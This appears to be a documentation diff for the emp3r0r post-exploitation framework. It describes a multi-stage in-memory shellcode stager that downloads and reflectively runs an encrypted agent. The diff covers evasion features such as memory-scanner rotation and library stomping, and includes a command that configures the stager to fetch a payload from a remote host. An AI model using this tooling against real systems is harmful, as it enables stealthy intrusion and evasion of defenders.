@@ -70,16 +70,26 @@ With this flow, the stager decrypts in memory, launches the agent, and the agent
 
 ## Shellcode Stager (`shellcode_stager`)
 
-The `shellcode_stager` module is an advanced stager that loads the agent payload directly from memory, similar to sRDI (Shellcode Reflective DLL Injection) on Windows. This technique avoids writing the agent binary to disk, significantly improving stealth.
+The `shellcode_stager` module is an advanced multi-stage stager that loads the agent payload directly from memory, similar to sRDI (Shellcode Reflective DLL Injection) on Windows. This technique avoids writing the agent binary to disk, significantly improving stealth.
 
 ### Features
 
+- **True Multi-Stage Design**:
+  - **Stage 0 (`stager.bin`)**: micro downloader (network + memory syscalls only).
+  - **Stage 1 (`loader.bin`)**: reflective loader (AES + DEFLATE + ELF runtime logic).
 - **In-Memory Loading**: Loads ELF binaries directly from memory (sRDI-like).
-- **Encryption & Compression**: Supports AES encryption and compression for the payload.
+- **Encryption & Compression**: AES-CTR + DEFLATE are handled in Stage 1.
 - **Multiple Protocols**: Supports HTTP, TCP, and UDP for payload delivery.
 - **Shared Memory Execution**: Executes the agent in a shared memory space, allowing the stager to manage the agent's lifecycle (e.g., suspension and resumption).
 - **Self-Suspension & Payload Rotation**: The agent can suspend itself and signal the stager to re-encrypt (rotate) the payload in memory with a new XOR key while idle, periodically rotating to evade memory scanners.
 - **Library Stomping**: Can stomp (overwrite) existing system libraries in memory to host the agent/modules, restoring the original mappings when finished.
+
+### Runtime Flow
+
+1. Stage 0 connects to the listener and downloads a combined blob into a single executable `mmap` buffer.
+2. Stage 0 jumps to the beginning of the blob and passes `(base_addr, total_size)` to Stage 1.
+3. Stage 1 uses `STAGE1_SIZE` to locate appended payload bytes.
+4. Stage 1 decrypts + inflates the payload in memory, then forks and reflectively runs the Go ELF.
 
 ### Configuration
 
@@ -97,12 +107,15 @@ Use the `shellcode_stager` module in the emp3r0r console.
 
 ### Usage
 
-1.  **Start the Listener**: Ensure your listener is running and serving the payload.
+1.  **Start the Listener**: Ensure your listener serves `loader.bin + encrypted/compressed agent payload`.
 2.  **Configure Stager**:
     ```bash
     shellcode_stager --LISTENER_TYPE HTTP --DOWNLOAD_HOST 192.168.1.100 --DOWNLOAD_PORT 8080 --DOWNLOAD_PATH /agent.enc --DOWNLOAD_KEY my_secret_key
     ```
 3.  **Deploy**: The module will generate a shellcode payload that you can inject or execute on the target.
+
+> [!NOTE]
+> Build outputs for `shellcode_stager` now include both `stager.bin` (Stage 0) and `loader.bin` (Stage 1).
 
 ## Manual Compilation
 
